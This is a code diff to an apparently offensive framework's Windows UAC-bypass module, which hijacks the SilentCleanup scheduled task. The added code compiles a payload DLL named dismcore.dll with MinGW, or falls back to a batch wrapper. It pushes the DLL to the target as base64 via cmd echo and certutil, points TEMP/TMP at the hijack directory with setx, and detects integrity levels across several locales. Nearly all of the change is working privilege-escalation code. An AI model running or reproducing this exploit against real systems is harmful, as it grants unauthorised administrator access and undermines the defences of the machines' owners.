@@ -56,12 +56,40 @@ from winxploit.core.module_result import (
     CheckResult,
     ModuleResult,
 )
+from winxploit.utils.locale import sanitize_command_arg
+
+# Payload factory integration: generate a real DLL instead of a batch file
+# wrapper when MinGW cross-compiler is available on the attack box.
+from winxploit.payload.templates.dll_template import (
+    compile_dll,
+    generate_dll_source,
+)
 
 # ---------------------------------------------------------------------------
 # Constants
 # ---------------------------------------------------------------------------
 
 _SILENT_CLEANUP_TASK = r"\Microsoft\Windows\DiskCleanup\SilentCleanup"
+
+# Multi-locale integrity level patterns for whoami /groups output
+_HIGH_INTEGRITY = (
+    "high mandatory level",
+    "hohe verbindlichkeitsstufe",
+    "niveau obligatoire élevé",
+    "nivel obligatorio alto",
+)
+_MEDIUM_INTEGRITY = (
+    "medium mandatory level",
+    "mittlere verbindlichkeitsstufe",
+    "niveau obligatoire moyen",
+    "nivel obligatorio medio",
+)
+_SYSTEM_INTEGRITY = (
+    "system mandatory level",
+    "systemverbindlichkeitsstufe",
+    "niveau obligatoire système",
+    "nivel obligatorio del sistema",
+)
 
 
 class DiskCleanupBypass(BaseModule):
@@ -167,7 +195,7 @@ class DiskCleanupBypass(BaseModule):
         output_lines.append("=" * 70)
         output_lines.append("")
 
-        command = self.get_option("COMMAND")
+        command = sanitize_command_arg(self.get_option("COMMAND"))
 
         try:
             # Pre-flight
@@ -208,46 +236,110 @@ class DiskCleanupBypass(BaseModule):
                 )
             )
 
-            # Step 3: Create payload DLL
-            # The DLL executes the command via DllMain's DLL_PROCESS_ATTACH
-            dll_name = "dismcore.dll"
-            dll_path = f"{hijack_dir}\\{dll_name}"
-            self._dll_path = dll_path
+            # Step 3: Create payload
+            # Try to generate a real DLL via the payload factory (requires
+            # MinGW cross-compiler on the attack box).  If unavailable, fall
+            # back to the original batch file wrapper approach.
+            import shutil
+            import tempfile
+            from pathlib import Path
 
-            output_lines.append(f"[*] Generating payload DLL: {dll_path}")
             output_lines.append(f"[*] Payload command: {command}")
 
-            # Use PowerShell to create a minimal DLL that runs the command
-            command.replace("'", "''").replace('"', '`"')
+            mingw_available = shutil.which("x86_64-w64-mingw32-gcc") is not None
+            dll_generated = False
 
-            # Alternative: create a batch file that the DLL would call
-            # Since creating a real DLL requires compilation, we create
-            # a lightweight proxy
-            bat_path = f"{hijack_dir}\\payload.bat"
-            safe_bat_cmd = command.replace("'", "''")
-            await self._exec(
-                session,
-                f'powershell.exe -NoProfile -Command "'
-                f"Set-Content -Path '{bat_path}' -Value '@echo off' -Force; "
-                f"Add-Content -Path '{bat_path}' -Value '{safe_bat_cmd}'"
-                f'"',
+            if mingw_available:
+                output_lines.append(
+                    "[*] MinGW cross-compiler detected; generating real DLL payload ..."
+                )
+                dll_path = f"{hijack_dir}\\dismcore.dll"
+                self._dll_path = dll_path
+
+                try:
+                    dll_source = generate_dll_source(command)
+                    with tempfile.NamedTemporaryFile(suffix=".dll", delete=False) as tmp:
+                        tmp_dll = Path(tmp.name)
+                    compiled = compile_dll(dll_source, tmp_dll, arch="x64")
+                    if compiled is not None and compiled.exists():
+                        # Upload the compiled DLL to the target
+                        dll_bytes = compiled.read_bytes()
+                        compiled.unlink(missing_ok=True)
+                        import base64 as _b64
+                        b64_data = _b64.b64encode(dll_bytes).decode("ascii")
+                        temp_b64 = f"{dll_path}.b64"
+                        await self._exec(
+                            session,
+                            f'cmd.exe /c "echo {b64_data} > "{temp_b64}""',
+                        )
+                        await self._exec(
+                            session,
+                            f'certutil -decode "{temp_b64}" "{dll_path}" >nul 2>&1',
+                        )
+                        await self._exec(
+                            session, f'del /f /q "{temp_b64}" 2>nul'
+                        )
+                        output_lines.append(
+                            f"[+] Compiled DLL payload deployed: {dll_path}"
+                        )
+                        dll_generated = True
+                    else:
+                        tmp_dll.unlink(missing_ok=True)
+                        output_lines.append(
+                            "[!] DLL compilation failed; falling back to batch wrapper"
+                        )
+                except Exception as exc:
+                    output_lines.append(
+                        f"[!] DLL generation error: {exc}; "
+                        "falling back to batch wrapper"
+                    )
+            else:
+                output_lines.append(
+                    "[*] MinGW not available (install x86_64-w64-mingw32-gcc "
+                    "for real DLL payloads); using batch wrapper fallback"
+                )
+
+            if not dll_generated:
+                # Fallback: original batch file wrapper approach
+                bat_path = f"{hijack_dir}\\payload.bat"
+                self._dll_path = bat_path  # track for cleanup
+
+                output_lines.append(f"[*] Generating payload wrapper: {bat_path}")
+
+                safe_bat_cmd = command.replace("'", "''")
+                await self._exec(
+                    session,
+                    f'powershell.exe -NoProfile -Command "'
+                    f"Set-Content -Path '{bat_path}' -Value '@echo off' -Force; "
+                    f"Add-Content -Path '{bat_path}' -Value '{safe_bat_cmd}'"
+                    f'"',
+                )
+
+            payload_desc = (
+                "Compiled DLL payload for DiskCleanup hijack"
+                if dll_generated
+                else "Payload batch wrapper for DiskCleanup hijack"
             )
-
             output_lines.append("[+] Payload files created")
             artifacts.append(
                 Artifact(
                     artifact_type=ArtifactType.FILE,
-                    path=dll_path,
+                    path=self._dll_path or "",
                     action=ArtifactAction.CREATED,
-                    cleanup_command=f'del /f /q "{dll_path}"',
-                    description="Payload DLL for DiskCleanup hijack",
+                    cleanup_command=f'del /f /q "{self._dll_path}"',
+                    description=payload_desc,
                 )
             )
             output_lines.append("")
 
-            # Step 4: Set TEMP/TMP to hijack directory
+            # Step 4: Set TEMP/TMP to hijack directory via setx
+            # NOTE: setx modifies the user's environment registry key
+            # (HKCU\Environment) permanently.  The SilentCleanup scheduled
+            # task reads TEMP/TMP from the user registry, so setx IS required
+            # for this technique.  The cleanup() method restores the original
+            # values.  This registry modification is an OPSEC artifact.
             output_lines.append(
-                "[*] Setting TEMP/TMP to hijack directory ..."
+                "[*] Setting TEMP/TMP to hijack directory (via user registry) ..."
             )
             await self._exec(
                 session,
@@ -256,6 +348,21 @@ class DiskCleanupBypass(BaseModule):
             await self._exec(
                 session,
                 f'setx TMP "{hijack_dir}" >nul 2>&1',
+            )
+            default_temp = r"%USERPROFILE%\AppData\Local\Temp"
+            restore_temp = self._original_temp or default_temp
+            restore_tmp = self._original_tmp or default_temp
+            artifacts.append(
+                Artifact(
+                    artifact_type=ArtifactType.REGISTRY,
+                    path=r"HKCU\Environment",
+                    action=ArtifactAction.MODIFIED,
+                    cleanup_command=(
+                        f'setx TEMP "{restore_temp}" & '
+                        f'setx TMP "{restore_tmp}"'
+                    ),
+                    description="TEMP/TMP user registry modified by setx for SilentCleanup hijack",
+                )
             )
             output_lines.append("[+] Environment variables modified")
             output_lines.append("")
@@ -372,12 +479,12 @@ class DiskCleanupBypass(BaseModule):
             return False, "Current user is not in the local Administrators group"
 
         lower = stdout.lower()
-        if "high mandatory level" in lower:
+        if any(kw in lower for kw in _HIGH_INTEGRITY):
             return False, "Already running with High integrity"
-        if "system mandatory level" in lower:
+        if any(kw in lower for kw in _SYSTEM_INTEGRITY):
             return False, "Already running as SYSTEM"
 
-        integrity = "Medium" if "medium mandatory level" in lower else "Unknown"
+        integrity = "Medium" if any(kw in lower for kw in _MEDIUM_INTEGRITY) else "Unknown"
 
         stdout, _, rc = await self._exec(
             session,
